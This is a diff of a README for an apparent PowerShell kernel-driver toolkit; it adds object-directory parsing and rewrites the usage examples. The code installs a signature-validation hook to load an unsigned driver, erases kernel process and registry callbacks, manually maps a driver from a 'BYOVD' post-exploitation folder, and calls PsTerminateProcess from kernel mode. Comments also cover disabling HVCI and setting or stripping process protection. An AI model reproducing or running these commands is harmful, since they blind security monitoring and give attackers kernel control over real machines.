@@ -82,6 +82,7 @@ These helpers don't use a dedicated IOCTL — they compose existing IOCTL wrappe
 - **Driver mapping:** manual PE/IAT/relocation mapping into kernel space
 - **Callbacks:** enumeration and removal/disabling across notify & object lists
 - **PTE binding:** mapping kernel VAs into user space via PTE/TLB manipulation
+- **Object directory:** recursive NT object namespace traversal and driver/symlink resolution[cite: 5]
 
 | Function | Description |
 |:--|:--|
@@ -92,6 +93,9 @@ These helpers don't use a dedicated IOCTL — they compose existing IOCTL wrappe
 | `Enum-Callback` | Enumerates or disables/removes kernel callbacks (`Process`, `Thread`, `ImageLoad`, `Registry`, `ObProcess`, `ObThread`) via PDB RVAs, exports, or `OB_CALLBACK_ENTRY` patching |
 | `Map-KernelAddress` | Remaps a kernel VA into a user-mode `VirtualAlloc` buffer by resolving its PA/PFN, patching the user PTE (`Present \| RW \| User \| NX`), and flushing TLB via `KeFlushSingleTb` |
 | `UnMap-KernelAddress` | Restores `OriginalPTE`, flushes TLB via `KeFlushSingleTb`, and frees the user buffer via `VirtualFree` |
+| `Invoke-VARead` | Safe kernel VA reader with bounds check, `NtHandle` cleanup, and optional `Int64` output |
+| `Parse-DriverFromDevice` | Resolves owning driver name/path from a device body or symlink with `DriverCache` |
+| `Parse-ObjectDirectory` | Walks the NT object directory tree starting at `ObpRootDirectoryObject` with loop detection and `-FilterPath` / `-AsObject` |[cite: 4, 5]
 
 **Supported Signers:** `None` · `Authenticode` · `CodeGen` · `Antimalware` · `Lsa` · `Windows` · `WinTcb` · `WinSystem` · `App`
 
@@ -125,60 +129,80 @@ sc start KernelHelper
 
 ### Use
 ```powershell
-# Open handle
+# ---------------------------------------------------------------------------
+# Configuration & Handle Validation
+# ---------------------------------------------------------------------------
+
+if (-not (Test-Path Function:\Invoke-SeValidateImageHeaderHook)) {
+  Write-Error "Load PPLcontrol.ps1 for missing exports"
+  return
+}
+
+# Windows 11 Case, Must Disable HVCI
+# Invoke-Driver, export from PPLcontrol.ps1
+# Invoke-Driver -DriverPath 'D:\Working Project\KernelHelper.sys' -DeviceName KernelHelper
+# $hFile = Session get from printOut
+
+# Windows 10 Case, HVCI is off by design
+# SeValidateImageHeaderHook, export from PPLcontrol.ps1
 Invoke-SeValidateImageHeaderHook -Install
-$hFile = Get-FileHandle KernelHelper
+$hFile = Get-DriverHandle KernelHelper -LoadService
 Invoke-SeValidateImageHeaderHook -Remove
+
 Assert-KernelHandle -Handle $hFile
+Write-Host
 
-# Read ntoskrnl PE header
-$nt = Get-KernelModuleInfo -Handle $hFile
-$sig = Read-KernelVaToUserAlloc -Handle $hFile -TargetVA $nt.ImageBase -Size 2 -AutoFree
-# → "MZ"
-
-# Translate VA → PA → map into user space
-$pa = Convert-VirtualToPhysicalAddress -Handle $hFile -VirtualAddress $nt.ImageBase
-$map = Map-PhysicalMemoryView -Handle $hFile -PhysicalAddress $pa.PhysicalAddress -Size 4096
-# use $map.MappedUserAddress ...
-Unmap-PhysicalMemoryView -Handle $hFile -MappedUserAddress $map.MappedUserAddress
-
-# Full CPU identification via CPUID
-$leaf0 = Invoke-Cpuid -Handle $hFile -FunctionId 0
-$leaf1 = Invoke-Cpuid -Handle $hFile -FunctionId 1
-
-# Read LSTAR (syscall handler)
-$lstar = Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000082
-
-# Allocate kernel pool, write to it, free it
-$pool = New-KernelPoolAlloc -Handle $hFile -Size 0x1000
-Write-KernelVaMemory -Handle $hFile -TargetVA $pool.KernelAddress -Bytes @(0xCC, 0xCC)
-Free-KernelPoolAlloc -Handle $hFile -KernelAddress $pool.KernelAddress
-
-# Inspect what protection csrss.exe is running at
-Get-ProcessProtection -Handle $hFile -ProcessId (Get-Process csrss)[0].Id
-
-# Make a process unkillable (WinTcb-Light)
-Set-ProcessProtection -Handle $hFile -ProcessId$pid -Signer WinTcb -Type PPL
-
-# Strip protection
-Set-ProcessProtection -Handle $hFile -ProcessId$pid -Signer None -Type None
-
-# Enumerate or erase kernel callbacks
-Enum-Callback -Handle $hFile -Type Process
-Enum-Callback -Handle $hFile -Type Registry -Erase -Slot 1
-Enum-Callback -Handle $hFile -Type ObProcess -Erase -Slot 0
-
-# Bind kernel VA into user space and restore on cleanup
-$bind = Map-KernelAddress -Handle $hFile -TargetVA $targetVA
 try {
-    $val = [Marshal]::ReadInt16($bind.Pointer)
+    
+    # Job here  
+
+    # Read Firmware tables
+    # Format-FirmwareTables -Handle $hFile
+    
+    # Enum Callbacks
+    # Enum-Callback -Handle $hFile -Type Process
+
+    # Bind Kernel Address to user
+    #[Int64]$TargetVA = (Get-NtBuildNumber).VA
+    #$BindRet = Map-KernelAddress -Handle $hFile -TargetVA $TargetVA
+    #[Marshal]::ReadInt16($BindRet.Pointer)
+    #UnMap-KernelAddress -BindResult $BindRet
+
+    # Parse object directory
+    #Parse-ObjectDirectory -Handle $hFile
+
+    # Read kernel VA & map PA -> user VA
+    # $ntVA = [Int64](Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe').ImageBase
+    # $pa   = (Convert-VirtualToPhysicalAddress -Handle $hFile -VirtualAddress $ntVA).PhysicalAddress
+    # $view = Map-PhysicalMemoryView -Handle $hFile -PhysicalAddress ([Int64]$pa) -Size 4096
+    # Unmap-PhysicalMemoryView -Handle $hFile -MappedUserAddress $view.MappedUserAddress
+
+    # Read process / VA / PA / page-table walk
+    # $pt = Resolve-PageTableWalk -Handle $hFile -VA64 ([Int64]$TargetVA) -ProcessID $PID
+    # (Read-PhysicalMemory -Handle $hFile -PhysicalAddress ([Int64]$pt.PhysicalAddress) -Size 8 -CacheType Cached).Bytes
+
+    # CPUID, MSRs & KPCR/IDT/GDT/TSS
+    # $cpuid = Invoke-Cpuid -Handle $hFile -FunctionId 0
+    # $lstar = (Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000082).Value
+    # $gs    = (Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000101).Value
+
+    # Manual driver mapping (AdvCare)
+    # Map-Driver -handle $hFile -DriverPath "D:\Software\MS Tools Pack\Post-Exploitation Tools\BYOVD\AdvCare.sys" -DriverName AdvCare -DeviceName AdvCare -DevicePrefix Device
+
+    # Terminate test Notepad process via PsTerminateProcess
+    # $psTerminate = Resolve-SymbolRva -FunctionName PsTerminateProcess
+    # $ntBase      = (Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe').ImageBase
+    # $proc        = Start-Process -FilePath Notepad -WindowStyle Normal -PassThru
+    # $eProc       = (Get-ProcessEprocess -Handle $hFile -ProcessId $proc.Id).EprocessAddress
+    # if ($ntBase -ne 0 -and $eProc -ne 0) {
+    #     $funcVA  = [Int64]$ntBase + [Int64]$psTerminate
+    #     $callRes = Invoke-KernelFunctionAtVa -Handle $hFile -FunctionVA $funcVA -Args @([Int64]$eProc, 0L)
+    #     Write-Host ("  [+] Call VA        : Ret 0x{0:X} | {1}" -f $callRes.ReturnValue, $callRes.Status.NTSTATUS)
+    # }
 }
 finally {
-    UnMap-KernelAddress -BindResult $bind
+  Release-IntPtr $hFile -Method NtHandle
 }
-
-# Cleanup
-Free-IntPtr $hFile -Method NtHandle
 ```
 
 ### Unload
